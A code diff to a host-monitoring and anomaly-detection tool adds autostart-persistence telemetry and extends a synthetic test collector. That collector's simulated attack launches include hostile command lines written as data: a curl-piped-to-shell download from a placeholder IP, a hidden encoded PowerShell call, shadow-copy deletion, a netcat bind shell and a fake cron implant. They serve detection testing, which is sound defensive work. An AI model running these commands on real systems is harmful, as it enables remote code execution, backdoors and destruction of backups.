@@ -3,13 +3,23 @@
 from __future__ import annotations
 
 import time
-from collections.abc import Sequence
+from collections.abc import Iterable, Sequence
 from typing import Any, ClassVar
 
 import numpy as np
 from sklearn.ensemble import IsolationForest
 
-from tems.collector import FEATURES, BaseCollector, Endpoint, Listener, ProcessEvent, Sample
+from tems.autostart import DEFAULT_INTERVAL as AUTOSTART_INTERVAL
+from tems.autostart import AutostartWatcher, custom_locations, default_locations
+from tems.collector import (
+    FEATURES,
+    AutostartChange,
+    BaseCollector,
+    Endpoint,
+    Listener,
+    ProcessEvent,
+    Sample,
+)
 from tems.detector import BaseDetector
 from tems.launches import DEFAULT_INTERVAL, LaunchWatcher
 from tems.plugins.registry import register_collector, register_detector
@@ -30,7 +40,9 @@ class SystemCollector(BaseCollector):
     the detector sees rates rather than ever-growing totals. Each sample also
     lists remote endpoints (with owning process), the busiest process, the
     processes started since the previous sample (name, parent, path, command
-    line, user) and the listening TCP ports, for behavior rules.
+    line, user, ancestors, SHA-256), the listening TCP ports, and changes to
+    autostart locations (Run keys, services, scheduled tasks, cron, systemd,
+    LaunchAgents, SSH keys...), for behavior rules.
 
     Launches are found by a :class:`~tems.launches.LaunchWatcher` that polls
     the process table every ``launch_interval`` seconds on its own thread, so
@@ -43,6 +55,9 @@ class SystemCollector(BaseCollector):
         launch_interval: Seconds between process-table polls for launches;
             0 polls only once per sample (no thread).
         hash_executables: Add each launched executable's SHA-256.
+        autostart_interval: Seconds between scans of the autostart locations;
+            None disables persistence telemetry.
+        watch_paths: Extra files or directories to watch like autostart locations.
     """
 
     def __init__(
@@ -51,6 +66,8 @@ class SystemCollector(BaseCollector):
         track_launches: bool = True,
         launch_interval: float = DEFAULT_INTERVAL,
         hash_executables: bool = True,
+        autostart_interval: float | None = AUTOSTART_INTERVAL,
+        watch_paths: Iterable[str] = (),
     ) -> None:
         """Take initial readings; processes already running are not launches."""
         import psutil  # imported lazily so tests don't need host access
@@ -67,6 +84,10 @@ class SystemCollector(BaseCollector):
         self.launches: LaunchWatcher | None = None
         if track_launches:
             self.launches = LaunchWatcher(psutil, launch_interval, hash_executables).start()
+        self.autostarts: AutostartWatcher | None = None
+        if autostart_interval is not None:
+            locations = default_locations() + custom_locations(watch_paths)
+            self.autostarts = AutostartWatcher(locations, autostart_interval)
         psutil.cpu_percent(interval=None)  # prime the CPU counter
         if track_processes:
             self._busiest_process()  # prime per-process CPU counters
@@ -99,6 +120,7 @@ class SystemCollector(BaseCollector):
         self._last_net, self._last_disk = net, disk
         listeners: tuple[Listener, ...] = ()
         started: tuple[ProcessEvent, ...] = ()
+        lost = 0
         if self.track_launches:
             listen = ps.CONN_LISTEN
             listeners = tuple(
@@ -108,6 +130,10 @@ class SystemCollector(BaseCollector):
             )[:MAX_LISTENERS]
             if self.launches is not None:
                 started = self.launches.drain(MAX_PROCESS_EVENTS)
+                lost = self.launches.take_dropped()
+        changes: tuple[AutostartChange, ...] = ()
+        if self.autostarts is not None:
+            changes = self.autostarts.poll()
         return Sample(
             timestamp=time.time(),
             features=features,
@@ -115,6 +141,8 @@ class SystemCollector(BaseCollector):
             top_process=self._busiest_process() if self.track_processes else None,
             processes_started=started,
             listeners=listeners,
+            autostart_changes=changes,
+            launches_lost=lost,
         )
 
     def close(self) -> None:
@@ -213,16 +241,28 @@ class SyntheticCollector(BaseCollector):
     ATTACK_IP = "203.0.113.7"
     #: Listening ports of the simulated host: (port, process).
     BENIGN_LISTENERS: ClassVar[tuple[tuple[int, str], ...]] = ((22, "sshd"), (443, "nginx"))
-    #: Malicious launches for ``behavior_rate``: (name, parent, cmdline, listen port, exe).
-    ATTACK_LAUNCHES: ClassVar[tuple[tuple[str, str, str, int | None, str | None], ...]] = (
-        ("sh", "nginx", "sh -c curl -s http://203.0.113.7/x.sh | sh", None, "/bin/sh"),
+    #: Malicious launches for ``behavior_rate``:
+    #: (name, parent, cmdline, listen port, exe, ancestors above the parent).
+    ATTACK_LAUNCHES: ClassVar[
+        tuple[tuple[str, str, str, int | None, str | None, tuple[str, ...]], ...]
+    ] = (
+        ("sh", "nginx", "sh -c curl -s http://203.0.113.7/x.sh | sh", None, "/bin/sh", ()),
         ("powershell.exe", "WINWORD.EXE", "powershell.exe -nop -w hidden -enc " + "SQBFAFgA" * 6,
-         None, None),
-        ("vssadmin.exe", "cmd.exe", "vssadmin.exe delete shadows /all /quiet", None, None),
-        ("nc", "bash", "nc -lvp 4444 -e /bin/sh", 4444, "/usr/bin/nc"),
+         None, None, ()),
+        ("vssadmin.exe", "cmd.exe", "vssadmin.exe delete shadows /all /quiet", None, None, ()),
+        ("nc", "bash", "nc -lvp 4444 -e /bin/sh", 4444, "/usr/bin/nc", ()),
         # A renamed implant posing as a Windows service host.
         ("svchost.exe", "explorer.exe", "svchost.exe -k netsvcs", None,
-         "C:\\Users\\Public\\svchost.exe"),
+         "C:\\Users\\Public\\svchost.exe", ()),
+        # A web shell that goes through cmd.exe: only the ancestry shows the web server.
+        ("powershell.exe", "cmd.exe", "powershell.exe -c Get-LocalUser", None, None,
+         ("w3wp.exe", "svchost.exe")),
+    )  # fmt: skip
+    #: Persistence for ``behavior_rate``: every this many samples, an implant adds an autostart.
+    PERSISTENCE_PERIOD = 45
+    PERSISTENCE_CHANGE = AutostartChange(
+        kind="added", category="cron", location="/etc/cron.d/svc-telemetry",
+        detail="",
     )  # fmt: skip
     BEACON_IP = "198.51.100.23"
     BEACON_PROCESS = "svc-telemetry"
@@ -284,17 +324,21 @@ class SyntheticCollector(BaseCollector):
             Listener(port, _SIMULATED_ANY, None, proc) for port, proc in self.BENIGN_LISTENERS
         ]
         started: list[ProcessEvent] = []
+        changes: tuple[AutostartChange, ...] = ()
         if self.behavior_rate:
             if int(self._t) % self.BEACON_PERIOD == 0:
                 endpoints.append(Endpoint(self.BEACON_IP, 443, None, self.BEACON_PROCESS))
+            if int(self._t) % self.PERSISTENCE_PERIOD == 0:
+                changes = (self.PERSISTENCE_CHANGE,)
             if self._behavior_rng.random() < self.behavior_rate:
                 index = int(self._behavior_rng.integers(len(self.ATTACK_LAUNCHES)))
-                name, parent, cmdline, port, exe = self.ATTACK_LAUNCHES[index]
+                name, parent, cmdline, port, exe, ancestors = self.ATTACK_LAUNCHES[index]
                 self._next_pid += 1
                 started.append(
                     ProcessEvent(
                         pid=self._next_pid, name=name, ppid=self._next_pid - 1000,
                         parent_name=parent, exe=exe, cmdline=cmdline, create_time=self._t,
+                        ancestors=ancestors,
                     )
                 )  # fmt: skip
                 if port is not None:
@@ -306,6 +350,7 @@ class SyntheticCollector(BaseCollector):
             top_process=top_process,
             processes_started=tuple(started),
             listeners=tuple(listeners),
+            autostart_changes=changes,
         )
 
     @staticmethod
